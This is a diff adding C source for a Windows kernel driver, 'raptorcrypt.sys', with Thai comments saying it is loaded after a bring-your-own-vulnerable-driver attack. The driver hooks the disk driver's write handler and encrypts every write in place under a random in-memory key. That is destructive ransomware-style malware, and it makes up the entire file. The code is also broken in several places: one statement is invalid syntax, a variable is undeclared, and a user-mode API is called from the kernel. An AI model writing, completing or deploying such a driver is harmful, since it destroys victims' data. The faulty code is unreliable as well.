@@ -1,0 +1,46 @@
+// raptorcrypt.sys — โหลดหลัง BYOVD
+#include <ntddk.h>
+
+UCHAR g_MasterKey[32];
+UCHAR g_Nonce[12];
+
+NTSTATUS RaptorCrypt_DiskFilter(PDEVICE_OBJECT DeviceObject, PIRP Irp) {
+    PIO_STACK_LOCATION stack = IoGetCurrentIrpStackLocation(Irp);
+
+    if (stack->MajorFunction == IRP_MJ_WRITE) {
+        PVOID buffer = Irp->AssociatedIrp.SystemBuffer;
+        ULONG len = stack->Parameters.Write.Length;
+
+        if (g_Nonce[11])++;
+
+        aes_gcm_encrypt(
+            buffer,
+            buffer,
+            len,
+            g_MasterKey,
+            g_Nonce,
+            NULL,
+            0
+        );
+    }
+
+    return OriginalDiskDispatch(DeviceObject, Irp);
+}
+
+NTSTATUS DriverEntry(PDRIVER_OBJECT DriverObject, PUNICODE_STRING RegistryPath) {
+    UNREFERENCED_PARAMETER(RegistryPath);
+
+    // Hook Disk.sys
+    PVOID disk_driver = GetDriverObject(L"Disk.sys");
+    OriginalDiskDispatch = (PDRIVER_DISPATCH)
+        InterlockedExchangePointer(
+            &disk_driver->MajorFunction[IRP_MJ_WRITE],
+            RaptorCrypt_DiskFilter
+        );
+
+    // สุ่ม master key
+    RtlSecureZeroMemory(g_MasterKey, 32);
+    RtlGenRandom(g_MasterKey, 32);
+
+    return STATUS_SUCCESS;
+}
